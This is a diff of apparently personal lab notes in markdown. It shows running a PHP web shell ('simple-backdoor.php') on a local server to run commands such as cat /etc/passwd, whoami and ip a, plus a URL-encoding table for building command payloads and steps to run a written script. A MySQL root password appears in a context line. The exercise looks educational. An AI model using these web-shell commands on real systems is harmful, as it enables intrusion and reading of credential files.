@@ -151,3 +151,40 @@ mysql -u root -p1Tookie --database=mysql -e "SHOW TABLES"
 <img width="530" height="317" alt="image" src="https://github.com/user-attachments/assets/d121fe33-7926-46e1-ae48-61953859ac6b" />
 
 ### PHP Web Server
+
+* in command prompt run
+
+`php -S 127.0.0.1:8090 -t .`
+
+
+* in a browser, navigate to localhost:8090/simple-backdoor.php?cmd=cat+/etc/passwd
+
+<img width="470" height="24" alt="image" src="https://github.com/user-attachments/assets/f8819db2-f465-4040-aa59-ce2250b40091" />
+
+* test with some other commands
+
+`ip a`
+
+<img width="652" height="298" alt="image" src="https://github.com/user-attachments/assets/78ffed53-4aec-46b2-a508-22c5cb502719" />
+
+`whoami`
+
+<img width="702" height="123" alt="image" src="https://github.com/user-attachments/assets/95471847-cb41-421c-abef-4afce085c25b" />
+
+* use `echo` to create a script.sh file that has an arbitrary command in it
+
+## Encoding Breakdown
+
+| Character | Encoded As | Why |
+|-----------|------------|-----|
+| ` ` (space) | `+` | URL standard for spaces in query params |
+| `#` | `%23` | Hash/fragment identifier |
+| `!` | `%21` | Special char |
+| `/` | `%2F` | Path separator |
+| `"` | `%22` | Quote |
+| `\n` (newline) | `%0A` | Line break |
+| `>` | `%3E` | Angle bracket |
+
+
+●   Change script.sh to executable
+●   Run your script.sh file
